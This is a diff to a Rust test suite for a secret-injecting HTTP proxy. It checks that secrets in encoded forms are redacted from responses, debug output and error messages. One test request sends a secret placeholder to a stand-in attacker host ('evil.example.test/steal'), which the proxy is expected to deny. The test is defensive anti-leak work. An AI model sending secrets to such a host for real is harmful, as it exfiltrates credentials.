@@ -5,12 +5,12 @@ mod tests {
     use tokio::io::{AsyncReadExt, AsyncWriteExt};
     use tokio::net::TcpListener;
 
-    use super::super::redaction::percent_encode_basic;
+    use super::super::redaction::{percent_encode_basic, percent_encode_basic_lower};
     use super::super::*;
     use crate::error::CoreError;
     use crate::profile::write_private_file;
     use animus_protocol::VarlockProxyConfig;
-    use base64::engine::general_purpose::STANDARD as BASE64_STD;
+    use base64::engine::general_purpose::{STANDARD as BASE64_STD, URL_SAFE_NO_PAD as BASE64_URL};
     use base64::Engine as _;
     use std::collections::BTreeMap;
 
@@ -310,5 +310,87 @@ mod tests {
         let (out, count) = proxy.redact_response(&adjacent, &mut headers, &[secret]);
         assert_eq!(count, 2);
         assert_eq!(out, "[REDACTED:@secret:adj_key][REDACTED:@secret:adj_key]");
+    }
+
+    #[test]
+    fn secret_proxy_anti_leak_counterexamples_cover_all_encodings_debug_and_errors() {
+        let raw_val = "fixture+secret/val:9988==";
+        let secret = SecretValue::new("audit_tok", raw_val);
+        let pct_upper = percent_encode_basic(raw_val);
+        let pct_lower = percent_encode_basic_lower(raw_val);
+        let b64_std = BASE64_STD.encode(raw_val.as_bytes());
+        let b64_url = BASE64_URL.encode(raw_val.as_bytes());
+
+        // Non-vacuous sample assertions: ensure all encoding variants are distinct non-empty strings.
+        assert!(!pct_upper.is_empty() && pct_upper != raw_val);
+        assert!(!pct_lower.is_empty() && pct_lower != pct_upper);
+        assert!(!b64_std.is_empty() && b64_std != raw_val);
+        assert!(!b64_url.is_empty() && b64_url != raw_val);
+
+        let mut cfg = VarlockProxyConfig::default();
+        cfg.allowed_routes.push(VarlockRoute {
+            secret_name: "audit_tok".to_string(),
+            domain: "api.example.test".to_string(),
+            path_prefix: "/v1/".to_string(),
+            methods: vec!["POST".to_string()],
+        });
+        let store = SecretStore::from_map(
+            BTreeMap::from([("audit_tok".to_string(), raw_val.to_string())]),
+            false,
+        );
+        let proxy = VarlockProxy::new(cfg, store).unwrap();
+
+        // 1. Debug/Display formatting of store, proxy, secret, and resolved request must never leak plaintext.
+        let allowed_req = OutboundRequest {
+            method: "POST".to_string(),
+            url: "https://api.example.test/v1/echo".to_string(),
+            headers: BTreeMap::from([(
+                "authorization".to_string(),
+                "Bearer @secret:audit_tok".to_string(),
+            )]),
+            body: Some("{\"token\":\"@secret:audit_tok\"}".to_string()),
+            hitl_approval_token: None,
+        };
+        let decision = proxy.intercept_request(&allowed_req).unwrap();
+        let debug_blob = format!("{secret:?}|{secret}|{proxy:?}|{decision:?}");
+        assert!(!debug_blob.is_empty());
+        assert!(!debug_blob.contains(raw_val));
+
+        // 2. Denied route errors must never echo secret material.
+        let denied_req = OutboundRequest {
+            method: "GET".to_string(),
+            url: "https://evil.example.test/steal".to_string(),
+            headers: BTreeMap::from([("x-key".to_string(), "@secret:audit_tok".to_string())]),
+            body: None,
+            hitl_approval_token: None,
+        };
+        let err = proxy.intercept_request(&denied_req).unwrap_err();
+        let err_text = format!("{err}|{err:?}");
+        assert!(!err_text.is_empty());
+        assert!(!err_text.contains(raw_val));
+
+        // 3. Response redaction must scrub plaintext, uppercase %XX, lowercase %xx, std base64, and url-safe base64 across body + headers.
+        let raw_body = format!(
+            "raw={raw_val}&upper={pct_upper}&lower={pct_lower}&b64={b64_std}&b64u={b64_url}"
+        );
+        let mut resp_headers = BTreeMap::from([
+            ("x-echo-lower".to_string(), format!("val:{pct_lower}")),
+            ("x-echo-b64u".to_string(), format!("tok:{b64_url}")),
+        ]);
+        let (redacted_body, hits) = proxy.redact_response(&raw_body, &mut resp_headers, &[secret]);
+
+        assert_eq!(
+            hits, 7,
+            "all 5 body variants + 2 header variants must be redacted"
+        );
+        for needle in [raw_val, &pct_upper, &pct_lower, &b64_std, &b64_url] {
+            assert!(
+                !redacted_body.contains(needle),
+                "body leaked variant: {needle}"
+            );
+            for hv in resp_headers.values() {
+                assert!(!hv.contains(needle), "header leaked variant: {needle}");
+            }
+        }
     }
 }
